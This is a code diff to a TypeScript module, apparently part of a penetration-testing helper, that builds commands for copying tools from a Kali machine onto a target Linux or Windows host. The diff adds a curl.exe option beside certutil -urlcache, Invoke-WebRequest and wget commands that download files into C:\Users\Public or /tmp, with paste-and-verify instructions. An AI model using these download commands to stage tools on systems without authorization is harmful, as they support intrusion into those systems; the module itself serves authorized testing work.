@@ -1,11 +1,11 @@
 import { hostOrIp } from "./scope-target.ts";
 
 export type TransferOs = "linux" | "windows";
-export type TransferClient = "curl" | "wget" | "certutil" | "iwr";
+export type TransferClient = "curl" | "wget" | "certutil" | "iwr" | "curl-win";
 
 const CLIENTS: Record<TransferOs, TransferClient[]> = {
   linux: ["curl", "wget"],
-  windows: ["certutil", "iwr"],
+  windows: ["certutil", "iwr", "curl-win"],
 };
 
 function hostOk(value: string): boolean {
@@ -57,13 +57,15 @@ export function transferPlan(input: {
         ? `wget ${url} -O /tmp/${named.base}`
         : input.client === "certutil"
           ? `certutil -urlcache -split -f ${url} C:\\Users\\Public\\${named.base}`
-          : `powershell -c "Invoke-WebRequest ${url} -OutFile C:\\Users\\Public\\${named.base}"`;
+          : input.client === "curl-win"
+            ? `curl.exe -o C:\\Users\\Public\\${named.base} ${url}`
+            : `powershell -c "Invoke-WebRequest ${url} -OutFile C:\\Users\\Public\\${named.base}"`;
   return {
     command,
     url,
     why:
       input.os === "windows"
-        ? "Paste this on the Windows host. certutil -urlcache -split -f fetches the URL into that path. IWR is Invoke-WebRequest, and -OutFile is the same save. Then dir the file and compare the size with Kali. A few hundred bytes is an HTML page, not the tool."
+        ? "Paste this on the Windows host. certutil -urlcache -split -f fetches the URL into that path. IWR is Invoke-WebRequest, and -OutFile is the same save. curl.exe -o is the curl that ships with Windows 10 and later, and -o is the save path. Use curl.exe, not curl, because curl is an alias for Invoke-WebRequest in Windows PowerShell. Then dir the file and compare the size with Kali. A few hundred bytes is an HTML page, not the tool."
         : "Paste this on the Linux host. curl -o and wget -O both write the response to /tmp. Then ls -l on both sides. The sizes match, or the file is an error page. chmod +x only if you are about to run a binary.",
   };
 }
@@ -130,6 +132,7 @@ export function transferBundle(input: {
     { label: "wget", os: "linux", client: "wget" },
     { label: "certutil", os: "windows", client: "certutil" },
     { label: "iwr", os: "windows", client: "iwr" },
+    { label: "curl.exe", os: "windows", client: "curl-win" },
   ];
   const lines: { label: string; command: string }[] = [];
   for (const item of labels) {
